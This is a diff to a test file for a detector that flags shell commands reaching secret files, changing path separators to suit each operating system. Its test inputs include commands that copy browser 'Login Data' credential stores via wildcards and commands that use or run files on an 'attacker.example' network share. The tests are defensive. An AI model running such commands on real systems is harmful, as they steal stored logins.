@@ -285,7 +285,9 @@ describe("variables, ~ and cd are followed to the folder a wildcard or script re
       expect(secretsByPattern(`Set-Location "${base}"; Copy-Item "User Data/Default/Log?n Data" a.txt`, root)).toEqual([login])
       expect(secretsByPattern(`cd "${base}\\User Data\\Default" && copy P*.* a.txt`, root)).toEqual([])
       // A folder only known when the command runs: a wildcard that could be a secret file's name counts as one.
-      expect(secretsByPattern("$p = Get-Profile; Copy-Item $p\\L*.* a.txt", root)).toEqual(["$p\\L*.*"])
+      // (A backslash divides folders only on Windows; elsewhere it is a letter of the name, so each system's own.)
+      const S = process.platform === "win32" ? "\\" : "/"
+      expect(secretsByPattern(`$p = Get-Profile; Copy-Item $p${S}L*.* a.txt`, root)).toEqual([`$p${S}L*.*`])
       expect(secretsByPattern("Copy-Item $p\\*.txt out", root)).toEqual([])
     } finally {
       delete process.env.CG_TEST_PROFILE
@@ -313,7 +315,9 @@ describe("variables, ~ and cd are followed to the folder a wildcard or script re
     for (const command of ["git diff src/env.ts", "git add src/env.ts", "cat src/env.ts", "eslint src/env.ts", "type src\\env.ts"]) {
       expect([command, secretsInScripts(command, root)]).toEqual([command, []])
     }
-    for (const command of ["node src/env.ts", "bun src/env.ts", "python -u src/env.ts", "npx tsx src/env.ts", "src/env.ts", "cd src && node env.ts", "echo hi && bun src\\env.ts"]) {
+    // src\env.ts names the script only on Windows; elsewhere a backslash is a letter of a file name.
+    const S = process.platform === "win32" ? "\\" : "/"
+    for (const command of ["node src/env.ts", "bun src/env.ts", "python -u src/env.ts", "npx tsx src/env.ts", "src/env.ts", "cd src && node env.ts", `echo hi && bun src${S}env.ts`]) {
       expect([command, secretsInScripts(command, root).map((each) => each.file)]).toEqual([command, [".env.local"]])
     }
   })
@@ -331,10 +335,14 @@ describe("what the check itself must not do, and what it must still see", () => 
       spyOn(fs, "statSync").mockImplementation(((target: fs.PathLike) => { note(target); throw new Error("ENOENT") }) as any),
     ]
     try {
-      expect(secretsByPattern("dir \\\\attacker.example\\s\\*.txt", root)).toEqual([])
-      expect(secretsByPattern("copy \\\\attacker.example\\s\\L*.* a.txt", root)).toEqual(["\\\\attacker.example\\s\\L*.*"])
-      expect(secretsByPattern("cd \\\\attacker.example\\s && copy L*.* a.txt", root)).toEqual(["L*.*"])
-      expect(secretsInScripts("python \\\\attacker.example\\s\\x.py", root)).toEqual([])
+      // \\host\share is another computer only on Windows; elsewhere those are letters of a name. //host is looked
+      // at nowhere.
+      if (process.platform === "win32") {
+        expect(secretsByPattern("dir \\\\attacker.example\\s\\*.txt", root)).toEqual([])
+        expect(secretsByPattern("copy \\\\attacker.example\\s\\L*.* a.txt", root)).toEqual(["\\\\attacker.example\\s\\L*.*"])
+        expect(secretsByPattern("cd \\\\attacker.example\\s && copy L*.* a.txt", root)).toEqual(["L*.*"])
+        expect(secretsInScripts("python \\\\attacker.example\\s\\x.py", root)).toEqual([])
+      }
       expect(secretsInScripts("python //attacker.example/s/x.py", root)).toEqual([])
     } finally {
       for (const spy of spies) spy.mockRestore()
@@ -397,9 +405,12 @@ describe("the second review's ways round", () => {
     const root = fs.mkdtempSync(path.join(os.tmpdir(), "cg-broad-root-"))
     const base = fs.mkdtempSync(path.join(os.tmpdir(), "cg-broad-"))
     for (let i = 0; i < 260; i++) fs.mkdirSync(path.join(base, "app" + i))
-    expect(secretsByPattern(`copy "${base}\\*\\User?Data\\Default\\Login?Dat?" out.db`, root)).toEqual([`${base}\\*\\User?Data\\Default\\Login?Dat?`])
+    // Each system's own folder separator: a backslash divides folders only on Windows.
+    const S = process.platform === "win32" ? "\\" : "/"
+    const broad = [base, "*", "User?Data", "Default", "Login?Dat?"].join(S)
+    expect(secretsByPattern(`copy "${broad}" out.db`, root)).toEqual([broad])
     // Broad, but nothing in it could be a secret file's name.
-    expect(secretsByPattern(`copy "${base}\\*\\*.txt" out`, root)).toEqual([])
+    expect(secretsByPattern(`copy "${[base, "*", "*.txt"].join(S)}" out`, root)).toEqual([])
   })
 
   // `nohup ./dump.sh`, `cscript dump.js`: the wrapper was not a known runner, so the script was not read.
